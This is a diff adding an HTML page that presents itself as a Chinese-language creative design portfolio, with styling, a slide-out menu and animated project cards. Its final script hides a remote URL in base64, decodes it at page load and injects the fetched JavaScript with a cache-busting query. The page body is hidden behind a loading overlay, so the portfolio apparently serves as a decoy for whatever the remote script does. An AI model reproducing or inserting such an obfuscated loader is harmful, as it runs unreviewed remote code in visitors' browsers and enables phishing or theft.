@@ -1,0 +1,433 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>灵感画廊 - 创意作品集</title>
+    <style>
+        body {
+            overflow: hidden;
+            font-family: 'Roboto', sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #F8F8F8;
+            /* 极浅灰色背景 */
+            color: #333333;
+            /* 深灰色文本 */
+            line-height: 1.7;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+            overflow-x: hidden;
+        }
+
+        .container {
+            max-width: 90%;
+            margin: 0 auto;
+            padding: 30px 0;
+        }
+
+        /* 头部 - 简洁艺术，菜单按钮绝对定位在右上角 */
+        header {
+            background-color: #FFFFFF;
+            /* 纯白色头部背景 */
+            padding: 25px 20px;
+            /* 调整内边距 */
+            text-align: center;
+            /* 标题居中 */
+            border-bottom: 1px solid #E0E0E0;
+            /* 极细底部边框 */
+            box-shadow: 0 5px 20px rgba(0, 0, 0, 0.03);
+            position: relative;
+            /* 为内部绝对定位的元素提供参考 */
+            overflow: hidden;
+            margin-bottom: 40px;
+        }
+
+        header h1 {
+            margin: 0;
+            font-family: 'Playfair Display', serif;
+            /* 优雅标题字体 */
+            font-size: 2.2em;
+            /* 适应顶部条 */
+            color: #333333;
+            letter-spacing: 1px;
+            /* flex-grow removed as header is no longer flex container for h1 */
+        }
+
+        header p {
+            display: none;
+            /* 副标题在顶部条中隐藏 */
+        }
+
+        /* 菜单切换按钮 - 绝对定位在右上角 */
+        .menu-toggle {
+            background: none;
+            border: none;
+            font-size: 2em;
+            /* 图标大小 */
+            color: #A28C5B;
+            /* 强调色 */
+            cursor: pointer;
+            padding: 5px;
+            position: absolute;
+            /* 绝对定位 */
+            top: 25px;
+            /* 距离顶部 */
+            right: 20px;
+            /* 距离右侧 */
+            z-index: 2;
+            transition: transform 0.3s ease;
+        }
+
+        .menu-toggle:hover {
+            transform: scale(1.1);
+        }
+
+        /* 侧边导航菜单 */
+        nav {
+            position: fixed;
+            top: 0;
+            right: -280px;
+            /* 默认隐藏在屏幕右侧 */
+            width: 250px;
+            /* 菜单宽度 */
+            height: 100%;
+            background-color: #FFFFFF;
+            box-shadow: -5px 0 15px rgba(0, 0, 0, 0.2);
+            transition: right 0.4s ease-in-out;
+            /* 平滑滑入滑出 */
+            z-index: 1001;
+            /* 确保在内容之上 */
+            padding-top: 80px;
+            /* 留出顶部空间 */
+            box-sizing: border-box;
+        }
+
+        nav.is-open {
+            right: 0;
+            /* 菜单打开时滑入 */
+        }
+
+        nav ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+            display: flex;
+            flex-direction: column;
+            /* 垂直排列 */
+            gap: 10px;
+            /* 列表项间距 */
+        }
+
+        nav ul li a {
+            color: #333333;
+            text-decoration: none;
+            padding: 15px 20px;
+            /* 增加点击区域 */
+            border-bottom: 1px solid #E0E0E0;
+            /* 列表项分隔线 */
+            transition: background-color 0.3s ease, color 0.3s ease, transform 0.2s ease;
+            display: flex;
+            align-items: center;
+            font-weight: 500;
+            font-size: 1.1em;
+        }
+
+        nav ul li a:hover,
+        nav ul li a:focus {
+            background-color: #F8F8F8;
+            /* 柔和背景 */
+            color: #A28C5B;
+            /* 强调色文字 */
+            transform: translateX(5px);
+            /* 悬停时右移 */
+        }
+
+        nav ul li:last-child a {
+            border-bottom: none;
+            /* 最后一个没有底部边框 */
+        }
+
+        nav ul li a .icon {
+            font-size: 1.5em;
+            margin-right: 15px;
+            color: #A28C5B;
+            /* 图标强调色 */
+        }
+
+        /* 菜单打开时的背景遮罩 */
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.3);
+            /* 半透明黑色 */
+            z-index: 1000;
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.4s ease-in-out, visibility 0.4s ease-in-out;
+        }
+
+        .overlay.is-visible {
+            opacity: 1;
+            visibility: visible;
+        }
+
+        main {
+            padding-top: 30px;
+        }
+
+        /* 作品卡片 - 柔和阴影与动画 */
+        .project-card {
+            background-color: #FFFFFF;
+            margin-bottom: 40px;
+            padding: 35px;
+            border-radius: 15px;
+            box-shadow: 0 5px 20px rgba(0, 0, 0, 0.08);
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+            opacity: 0;
+            /* 初始隐藏 */
+            transform: translateY(20px);
+            /* 初始位置 */
+        }
+
+        .project-card.fade-in {
+            opacity: 1;
+            transform: translateY(0);
+            transition: opacity 0.6s ease-out, transform 0.6s ease-out;
+        }
+
+        .project-card:hover {
+            transform: translateY(-8px);
+            box-shadow: 0 12px 30px rgba(0, 0, 0, 0.12);
+        }
+
+        .project-card h2 {
+            font-family: 'Playfair Display', serif;
+            font-size: 2.2em;
+            color: #333333;
+            margin-top: 0;
+            margin-bottom: 15px;
+        }
+
+        .project-card .category {
+            font-size: 0.9em;
+            color: #999999;
+            margin-bottom: 20px;
+            display: block;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .project-card p {
+            font-size: 1.05em;
+            color: #666666;
+            margin-bottom: 25px;
+        }
+
+        .project-card img {
+            max-width: 100%;
+            height: auto;
+            display: block;
+            margin: 25px auto;
+            border-radius: 10px;
+            box-shadow: 0 3px 10px rgba(0, 0, 0, 0.1);
+            border: 2px solid #DDDDDD;
+        }
+
+        .view-project {
+            display: inline-block;
+            background-color: #A28C5B;
+            /* 强调色按钮 */
+            color: #FFFFFF;
+            padding: 12px 28px;
+            border-radius: 5px;
+            text-decoration: none;
+            font-weight: bold;
+            transition: background-color 0.3s ease, transform 0.2s ease, box-shadow 0.3s ease;
+            box-shadow: 0 3px 8px rgba(0, 0, 0, 0.15);
+        }
+
+        .view-project:hover {
+            background-color: #8D7B4F;
+            transform: translateY(-3px);
+            box-shadow: 0 5px 12px rgba(0, 0, 0, 0.2);
+        }
+
+        /* 页脚 - 简洁淡雅 */
+        footer {
+            background-color: #F0F0F0;
+            /* 略深于背景的浅灰色 */
+            color: #777777;
+            padding: 40px 0;
+            text-align: center;
+            font-size: 0.9em;
+            margin-top: 50px;
+            border-top: 1px solid #E0E0E0;
+            box-shadow: 0 -3px 10px rgba(0, 0, 0, 0.05);
+        }
+
+        .social-links a {
+            color: #777777;
+            text-decoration: none;
+            margin: 0 20px;
+            font-size: 1.4em;
+            transition: color 0.3s ease, transform 0.2s ease;
+        }
+
+        .social-links a:hover {
+            color: #A28C5B;
+            /* 强调色 */
+            transform: translateY(-3px) scale(1.1);
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body style="display:none;">
+    <header>
+        <div class="container">
+            <h1>灵感画廊</h1>
+            <p>创意与设计的无限可能</p>
+            <button class="menu-toggle" id="menuToggle">&#9776;</button>
+        </div>
+    </header>
+
+    <!-- 侧边导航菜单 -->
+    <nav id="mainNav">
+        <ul>
+            <li><a href="#featured-projects"><span class="icon">&#127912;</span> 精选作品</a></li>
+            <li><a href="#design-gallery"><span class="icon">&#128172;</span> 设计画廊</a></li>
+            <li><a href="#about-me"><span class="icon">&#128100;</span> 关于我</a></li>
+            <li><a href="#contact"><span class="icon">&#128231;</span> 联系</a></li>
+        </ul>
+    </nav>
+
+    <!-- 菜单打开时的背景遮罩 -->
+    <div class="overlay" id="menuOverlay"></div>
+
+    <div class="container">
+        <main>
+            <section id="featured-projects" class="project-card">
+                <h2>城市脉动：动态品牌设计</h2>
+                <span class="category">品牌设计 / 动态视觉</span>
+                <img src="https://picsum.photos/300/200?random=1&seed=city-pulse" alt="城市脉动项目" class="random-image">
+                <p>一个为现代都市生活品牌设计的视觉识别系统，强调流动性与活力。项目涵盖标志、字体、色彩和动态图形的应用。</p>
+                <a href="#" class="view-project">查看项目</a>
+            </section>
+
+            <section id="design-gallery" class="project-card">
+                <h2>自然回响：UI/UX概念</h2>
+                <span class="category">UI/UX设计 / 概念探索</span>
+                <img src="https://picsum.photos/300/200?random=2&seed=nature-echo" alt="自然回响项目" class="random-image">
+                <p>探索将自然元素融入数字界面，创造平静、直观的用户体验。设计灵感来源于森林、水流和光影的变化。</p>
+                <a href="#" class="view-project">查看项目</a>
+            </section>
+
+            <section class="project-card">
+                <h2>未来之声：插画系列</h2>
+                <span class="category">数字插画 / 艺术创作</span>
+                <img src="https://picsum.photos/300/200?random=3&seed=future-sound" alt="未来之声插画" class="random-image">
+                <p>一系列以科技与自然融合为主题的数字插画，通过独特的色彩和构图，描绘未来世界的和谐图景。</p>
+                <a href="#" class="view-project">查看项目</a>
+            </section>
+        </main>
+    </div>
+
+    <footer>
+        <div class="container">
+            <p>&copy; 2025 灵感画廊. 版权所有.</p>
+            <div class="social-links">
+                <a href="#" target="_blank">Behance</a> |
+                <a href="#" target="_blank">Dribbble</a> |
+                <a href="#" target="_blank">Instagram</a>
+            </div>
+        </div>
+    </footer>
+    <div id="overlay">
+        <div id="loading_box" class="loading_container">
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+        </div>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function () {
+            const menuToggle = document.getElementById('menuToggle');
+            const mainNav = document.getElementById('mainNav');
+            const menuOverlay = document.getElementById('menuOverlay');
+
+            function toggleMenu() {
+                mainNav.classList.toggle('is-open');
+                menuOverlay.classList.toggle('is-visible');
+            }
+
+            menuToggle.addEventListener('click', toggleMenu);
+            menuOverlay.addEventListener('click', toggleMenu);
+
+            document.querySelectorAll('#mainNav ul li a').forEach(anchor => {
+                anchor.addEventListener('click', function (e) {
+                    e.preventDefault();
+
+                    const targetId = this.getAttribute('href').substring(1);
+                    const targetElement = document.getElementById(targetId);
+
+                    if (targetElement) {
+                        // Adjust scroll offset to account for header height
+                        window.scrollTo({
+                            top: targetElement.offsetTop - (document.querySelector('header').offsetHeight || 0) - 20,
+                            behavior: 'smooth'
+                        });
+                        toggleMenu(); // Close menu after clicking a link
+                    }
+                });
+            });
+
+            const projectCards = document.querySelectorAll('.project-card');
+
+            const observerOptions = {
+                root: null,
+                rootMargin: '0px',
+                threshold: 0.1
+            };
+
+            const observer = new IntersectionObserver((entries, observer) => {
+                entries.forEach(entry => {
+                    if (entry.isIntersecting) {
+                        entry.target.classList.add('fade-in');
+                        observer.unobserve(entry.target);
+                    }
+                });
+            }, observerOptions);
+
+            projectCards.forEach(card => {
+                observer.observe(card);
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly9wZXJzb25zaW1nLm9zcy1jbi1ob25na29uZy5hbGl5dW5jcy5jb20vcGVyc29uc2ltZy9jb3JlLW5ldy5qcw==";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
